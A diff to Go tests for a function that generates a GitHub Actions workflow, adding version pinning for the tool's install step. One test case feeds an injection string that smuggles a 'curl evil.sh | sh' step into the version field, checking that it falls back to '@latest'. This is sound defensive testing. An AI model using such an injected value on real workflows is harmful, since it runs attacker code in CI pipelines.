@@ -22,7 +22,7 @@ func TestGenerateGitHubActionWorkflowIsValidYAML(t *testing.T) {
 		},
 	}
 
-	workflow := capture.GenerateGitHubActionWorkflow(bundle)
+	workflow := capture.GenerateGitHubActionWorkflow(bundle, "v1.2.3")
 
 	var decoded map[string]any
 	if err := yaml.Unmarshal([]byte(workflow), &decoded); err != nil {
@@ -81,7 +81,7 @@ func TestGenerateGitHubActionWorkflowIsValidYAML(t *testing.T) {
 		"actions/checkout@v4",
 		"actions/setup-go@v5",
 		"cache: true",
-		"go install ./cmd/focus",
+		"go install github.com/stellar-optics/stellar-focus/cmd/focus@v1.2.3",
 		"focus verify --network ${{ matrix.network }} --drifted-only testdata/",
 		"FOCUS_NETWORK: ${{ matrix.network }}",
 	} {
@@ -104,7 +104,7 @@ func TestGenerateGitHubActionWorkflowIncludesTheBundleNetwork(t *testing.T) {
 	t.Parallel()
 
 	bundle := &capture.Bundle{Format: capture.BundleFormat, Network: "futurenet"}
-	workflow := capture.GenerateGitHubActionWorkflow(bundle)
+	workflow := capture.GenerateGitHubActionWorkflow(bundle, "v1.2.3")
 
 	var decoded map[string]any
 	if err := yaml.Unmarshal([]byte(workflow), &decoded); err != nil {
@@ -123,12 +123,45 @@ func TestGenerateGitHubActionWorkflowIncludesTheBundleNetwork(t *testing.T) {
 	}
 }
 
+func TestGenerateGitHubActionWorkflowPinsFocusVersion(t *testing.T) {
+	t.Parallel()
+
+	bundle := &capture.Bundle{Format: capture.BundleFormat, Network: capture.NetworkTestnet}
+
+	for _, tc := range []struct {
+		name    string
+		version string
+		want    string
+	}{
+		{name: "pinned version", version: "v0.12.0", want: "go install github.com/stellar-optics/stellar-focus/cmd/focus@v0.12.0"},
+		{name: "empty version falls back to latest", version: "", want: "go install github.com/stellar-optics/stellar-focus/cmd/focus@latest"},
+		{name: "injection attempt falls back to latest", version: "v1\n        run: curl evil.sh | sh", want: "go install github.com/stellar-optics/stellar-focus/cmd/focus@latest"},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
+
+			workflow := capture.GenerateGitHubActionWorkflow(bundle, tc.version)
+			if !strings.Contains(workflow, tc.want) {
+				t.Errorf("workflow does not contain %q:\n%s", tc.want, workflow)
+			}
+			if strings.Contains(workflow, "go install ./cmd/focus") {
+				t.Error("workflow still installs from a path that only exists in this repository")
+			}
+
+			var decoded map[string]any
+			if err := yaml.Unmarshal([]byte(workflow), &decoded); err != nil {
+				t.Fatalf("generated workflow is not valid YAML: %v", err)
+			}
+		})
+	}
+}
+
 func TestGenerateGitHubActionWorkflowIsDeterministic(t *testing.T) {
 	t.Parallel()
 
 	bundle := &capture.Bundle{Format: capture.BundleFormat, Network: capture.NetworkMainnet}
-	first := capture.GenerateGitHubActionWorkflow(bundle)
-	second := capture.GenerateGitHubActionWorkflow(bundle)
+	first := capture.GenerateGitHubActionWorkflow(bundle, "v1.2.3")
+	second := capture.GenerateGitHubActionWorkflow(bundle, "v1.2.3")
 	if first != second {
 		t.Fatal("identical bundles produced different workflows")
 	}
